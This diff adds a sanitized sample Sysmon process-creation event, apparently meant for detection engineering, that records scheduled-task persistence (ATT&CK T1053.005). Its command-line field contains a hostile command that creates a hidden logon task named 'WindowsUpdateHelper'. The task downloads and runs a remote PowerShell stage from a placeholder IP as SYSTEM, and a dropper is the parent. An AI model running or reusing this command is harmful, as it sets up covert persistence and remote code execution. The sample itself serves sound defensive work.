@@ -1,0 +1,46 @@
+<!-- Sample Sysmon EventID 1 - Process Creation -->
+<!-- Technique: T1053.005 - Scheduled Task/Job: Scheduled Task -->
+<!-- Sanitized: real hostnames/IPs/usernames replaced with placeholders -->
+<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'>
+  <System>
+    <Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/>
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime='2024-01-15T16:31:08.223Z'/>
+    <EventRecordID>51789</EventRecordID>
+    <Correlation/>
+    <Execution ProcessID='4' ThreadID='124'/>
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>WORKSTATION-05.corp.local</Computer>
+    <Security UserID='S-1-5-18'/>
+  </System>
+  <EventData>
+    <Data Name='RuleName'>-</Data>
+    <Data Name='UtcTime'>2024-01-15 16:31:08.223</Data>
+    <Data Name='ProcessGuid'>{B8C9D0E1-BCDE-F012-3456-789012345678}</Data>
+    <Data Name='ProcessId'>5532</Data>
+    <Data Name='Image'>C:\Windows\System32\schtasks.exe</Data>
+    <Data Name='FileVersion'>10.0.19041.1</Data>
+    <Data Name='Description'>Task Scheduler Configuration Tool</Data>
+    <Data Name='Product'>Microsoft® Windows® Operating System</Data>
+    <Data Name='Company'>Microsoft Corporation</Data>
+    <Data Name='OriginalFileName'>schtasks.exe</Data>
+    <Data Name='CommandLine'>schtasks.exe /create /sc ONLOGON /tn "WindowsUpdateHelper" /tr "powershell.exe -w hidden -c IEX(New-Object Net.WebClient).DownloadString('http://192.168.1.200/stage2')" /ru SYSTEM /f</Data>
+    <Data Name='CurrentDirectory'>C:\Windows\Temp\</Data>
+    <Data Name='User'>CORP\bob.wilson</Data>
+    <Data Name='LogonGuid'>{C9D0E1F2-CDE0-1234-5678-90123456789A}</Data>
+    <Data Name='LogonId'>0x3c5f7</Data>
+    <Data Name='TerminalSessionId'>1</Data>
+    <Data Name='IntegrityLevel'>High</Data>
+    <Data Name='Hashes'>MD5=15BA3C673523C09CC7C10F5B5B0B7D43,SHA256=C9D0E1F2A3B4C5D6E7F8091011121314151617181920212223242526272829303132</Data>
+    <Data Name='ParentProcessGuid'>{D0E1F203-DEF0-2345-6789-01234567890B}</Data>
+    <Data Name='ParentProcessId'>4824</Data>
+    <Data Name='ParentImage'>C:\Users\bob.wilson\AppData\Local\Temp\dropper.exe</Data>
+    <Data Name='ParentCommandLine'>C:\Users\bob.wilson\AppData\Local\Temp\dropper.exe --persist</Data>
+    <Data Name='ParentUser'>CORP\bob.wilson</Data>
+  </EventData>
+</Event>
